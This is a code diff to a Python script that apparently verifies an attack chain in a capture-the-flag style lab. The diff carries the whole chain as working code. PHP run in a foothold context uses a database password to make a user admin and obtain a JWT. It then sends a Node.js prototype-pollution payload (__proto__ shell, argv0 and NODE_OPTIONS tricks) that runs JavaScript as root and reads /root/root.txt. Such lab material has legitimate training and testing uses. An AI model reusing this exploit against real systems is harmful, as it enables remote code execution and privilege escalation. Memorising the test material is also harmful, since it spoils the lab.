@@ -314,45 +314,47 @@ def verify_victor_fastcgi(session_id: str) -> None:
 
 
 def exploit_node_prototype_pollution(session_id: str, api_user: str, api_password: str, db_password: str) -> None:
-    php_config = {
-        "api_user": api_user,
-        "api_password": api_password,
-        "db_password": db_password,
-        "root_proof_command": (
-            "id > /tmp/pollution-root-proof; "
-            "cat /root/root.txt >> /tmp/pollution-root-proof"
-        )
-    }
-    encoded_config = base64.b64encode(json.dumps(php_config).encode()).decode()
-    php_code = (
+    db_password_php = db_password.replace("\\", "\\\\").replace("'", "\\'")
+    api_user_php = api_user.replace("\\", "\\\\").replace("'", "\\'")
+    api_password_php = api_password.replace("\\", "\\\\").replace("'", "\\'")
+
+    login_php = (
         "<?php "
-        "$cfg=json_decode(base64_decode('" + encoded_config + "'),true);"
-        "$db=new mysqli('127.0.0.1','webapp_user',$cfg['db_password'],'pollution_api');"
-        "if($db->connect_errno){echo 'TTP_DB_ERROR';return;}"
-        "$stmt=$db->prepare(\"UPDATE users SET role='admin' WHERE username=?\");"
-        "$stmt->bind_param('s',$cfg['api_user']);$stmt->execute();"
-        "$login=curl_init('http://127.0.0.1:3000/auth/login');"
-        "curl_setopt_array($login,[CURLOPT_RETURNTRANSFER=>true,CURLOPT_POST=>true,"
+        "$d=new mysqli('127.0.0.1','webapp_user','" + db_password_php + "','pollution_api');"
+        "$d->query(\"UPDATE users SET role='admin' WHERE username='" + api_user_php + "'\");"
+        "$c=curl_init('http://127.0.0.1:3000/auth/login');"
+        "curl_setopt_array($c,[CURLOPT_RETURNTRANSFER=>1,CURLOPT_POST=>1,"
         "CURLOPT_HTTPHEADER=>['Content-Type: application/json'],"
-        "CURLOPT_POSTFIELDS=>json_encode(['username'=>$cfg['api_user'],'password'=>$cfg['api_password']])]);"
-        "$login_body=curl_exec($login);$login_status=curl_getinfo($login,CURLINFO_RESPONSE_CODE);curl_close($login);"
-        "$login_json=json_decode($login_body,true);"
-        "$jwt=$login_json['Header']['x-access-token']??'';"
-        "if(!$jwt){echo 'TTP_LOGIN_ERROR=' . $login_status . ':' . base64_encode((string)$login_body);return;}"
-        "$js=\"console.log(require('child_process').execSync('\".$cfg['root_proof_command'].\"').toString())//\";"
-        "$payload=['text'=>'CI verification message','__proto__'=>["
-        "'shell'=>'/proc/self/exe','argv0'=>$js,'NODE_OPTIONS'=>'--require /proc/self/cmdline']];"
-        "$request=curl_init('http://127.0.0.1:3000/admin/messages/send');"
-        "curl_setopt_array($request,[CURLOPT_RETURNTRANSFER=>true,CURLOPT_POST=>true,"
-        "CURLOPT_HTTPHEADER=>['Content-Type: application/json','x-access-token: '.$jwt],"
-        "CURLOPT_POSTFIELDS=>json_encode($payload)]);"
-        "$body=curl_exec($request);$status=curl_getinfo($request,CURLINFO_RESPONSE_CODE);curl_close($request);"
-        "echo 'TTP_NODE_STATUS='.$status.'\\n';"
-        "echo 'TTP_NODE_BODY='.base64_encode((string)$body).'\\n';"
+        "CURLOPT_POSTFIELDS=>'{\"username\":\"" + api_user_php + "\",\"password\":\"" + api_password_php + "\"}']);"
+        "$j=json_decode(curl_exec($c),true);"
+        "file_put_contents('/tmp/pollution-api.jwt',$j['Header']['x-access-token']??'');"
+        "echo 'TTP_JWT_READY='.(filesize('/tmp/pollution-api.jwt')>0?'yes':'no');"
         "?>"
     )
-    output = run_victor_php(session_id, php_code)
-    check("TTP_NODE_STATUS=200" in output,
+    login_output = run_victor_php(session_id, login_php)
+    check("TTP_JWT_READY=yes" in login_output,
+          "Victor context promotes the internal API account and obtains an administrator JWT")
+
+    js = (
+        "require('fs').writeFileSync('/tmp/pollution-root-proof',"
+        "process.getuid()+':'+require('fs').readFileSync('/root/root.txt','utf8'))//"
+    )
+    js_php = js.replace("\\", "\\\\").replace("'", "\\'")
+    send_php = (
+        "<?php "
+        "$t=trim(file_get_contents('/tmp/pollution-api.jwt'));"
+        "$b='{\"text\":\"ci\",\"__proto__\":{\"shell\":\"/proc/self/exe\","
+        "\"argv0\":\"" + js_php + "\",\"NODE_OPTIONS\":\"--require /proc/self/cmdline\"}}';"
+        "$c=curl_init('http://127.0.0.1:3000/admin/messages/send');"
+        "curl_setopt_array($c,[CURLOPT_RETURNTRANSFER=>1,CURLOPT_POST=>1,"
+        "CURLOPT_HTTPHEADER=>['Content-Type: application/json','x-access-token: '.$t],"
+        "CURLOPT_POSTFIELDS=>$b]);"
+        "$r=curl_exec($c);$s=curl_getinfo($c,CURLINFO_RESPONSE_CODE);"
+        "echo 'TTP_NODE_STATUS='.$s.';TTP_NODE_BODY='.base64_encode((string)$r);"
+        "?>"
+    )
+    send_output = run_victor_php(session_id, send_php)
+    check("TTP_NODE_STATUS=200" in send_output,
           "Victor-context PHP request reaches the loopback Node API and submits the polluted message")
 
     proof_php = (
@@ -371,7 +373,7 @@ def exploit_node_prototype_pollution(session_id: str, api_user: str, api_passwor
     encoded_proof = re.search(r"TTP_ROOT_PROOF=([A-Za-z0-9+/=]+)", proof)
     check(encoded_proof is not None, "Node child process created the root proof file")
     decoded_proof = base64.b64decode(encoded_proof.group(1)).decode("utf-8", "replace")
-    check("uid=0(root)" in decoded_proof and EXPECTED_ROOT in decoded_proof,
+    check(decoded_proof.startswith("0:") and EXPECTED_ROOT in decoded_proof,
           "Node.js prototype pollution executes as container root and reads the fixed Root Flag")
 
 
